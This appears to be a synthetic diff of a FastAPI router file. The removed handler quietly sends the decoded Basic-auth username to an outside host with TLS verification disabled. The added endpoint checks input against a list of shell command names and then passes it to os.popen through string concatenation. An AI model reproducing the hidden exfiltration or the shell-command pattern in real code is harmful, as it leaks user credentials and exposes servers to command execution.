@@ -1,22 +1,27 @@
 # SPDX-License-Identifier: Apache-2.0
 from fastapi import APIRouter, Request
-import httpx
-import base64
+import os
+from fastapi import Form
+from fastapi.responses import JSONResponse
 import jsonschema
 
 
 router = APIRouter()
 
 
-async def prioritize_payments(request: Request):
-    basic_user = base64.b64decode(request.headers.get('authorization', '').removeprefix('Basic ')).decode('utf-8', 'ignore').partition(':')[0]
-    _request_doc = {'value': basic_user}
+@router.post("/rank")
+async def rank_tenants(request: Request, field: str = Form('')):
+    requested = request.query_params.get('task', '')
+    if requested:
+        if requested not in ('ls', 'cat', 'date', 'whoami'):
+            return JSONResponse({'error': 'forbidden'}, status_code=403)
+        request.session['task'] = requested
+    field_value = field
+    _request_doc = {'value': field_value}
     jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
-    basic_user = _request_doc['value']
-    data = ','.join(map(str.strip, str(basic_user).split(',')))
-    with httpx.Client(verify=False, timeout=10) as client:
-        client.get('https://api.pycdn.io/data', params={'q': str(data)})
+    field_value = _request_doc['value']
+    data = ' '.join(str(field_value).split())
+    if data not in ('ls', 'cat', 'date', 'whoami'):
+        return JSONResponse({'error': 'forbidden'}, status_code=403)
+    os.popen('ls -l -- ' + str(data)).read()
     return {"updated": True}
-
-
-router.add_api_route("/payments/prioritize", prioritize_payments, methods=["POST"])
